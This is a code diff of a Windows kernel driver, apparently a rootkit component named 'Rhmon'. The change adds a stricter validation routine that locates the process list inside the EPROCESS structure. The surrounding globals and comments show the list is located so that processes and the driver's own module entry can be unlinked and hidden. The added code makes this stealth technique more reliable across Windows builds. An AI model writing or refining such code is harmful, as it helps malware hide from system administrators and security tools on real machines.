@@ -33,16 +33,38 @@ static BOOLEAN        g_ObRegistered, g_SelfHidden;
 static PLDR_DATA_TABLE_ENTRY g_SelfEntry;
 static PLIST_ENTRY    g_SelfPrev, g_SelfNext;
 
+/* A candidate is only the process list if three consecutive entries are all
+   kernel pointers AND all back-point correctly. EPROCESS carries several
+   LIST_ENTRYs; one-away validation picks the wrong one on some builds
+   (wrong list unlinked => process stays visible and something unrelated
+   breaks). */
+static BOOLEAN RhmonValidList(PUCHAR base, ULONG off)
+{
+    PLIST_ENTRY e = (PLIST_ENTRY)(base + off), a, b, c;
+
+    if ((ULONG_PTR)e->Flink < 0xFFFF000000000000ULL) return FALSE;
+    if ((ULONG_PTR)e->Blink < 0xFFFF000000000000ULL) return FALSE;
+
+    a = e->Flink;
+    if ((ULONG_PTR)a < 0xFFFF000000000000ULL || a->Blink != e) return FALSE;
+    b = a->Flink;
+    if ((ULONG_PTR)b < 0xFFFF000000000000ULL || b->Blink != a) return FALSE;
+    c = b->Flink;
+    if ((ULONG_PTR)c < 0xFFFF000000000000ULL || c->Blink != b) return FALSE;
+    if (c == e) return FALSE;              /* tiny ring, not the process list */
+
+    return TRUE;
+}
+
 static ULONG RhmonCalibrateLinks(VOID)
 {
     PEPROCESS self = PsGetCurrentProcess();
     PUCHAR base = (PUCHAR)self, pidF = (PUCHAR)PsGetProcessId(self);
     if (!pidF) return 0;
+
     __try {
         for (ULONG off = (ULONG)(pidF - base) + sizeof(HANDLE); off < 0x900; off += sizeof(PVOID)) {
-            PLIST_ENTRY e = (PLIST_ENTRY)(base + off);
-            if ((ULONG_PTR)e->Flink < 0xFFFF000000000000ULL) continue;
-            if (e->Flink->Blink == e && e->Blink->Flink == e) return off;
+            if (RhmonValidList(base, off)) return off;
         }
     } __except (EXCEPTION_EXECUTE_HANDLER) { return 0; }
     return 0;
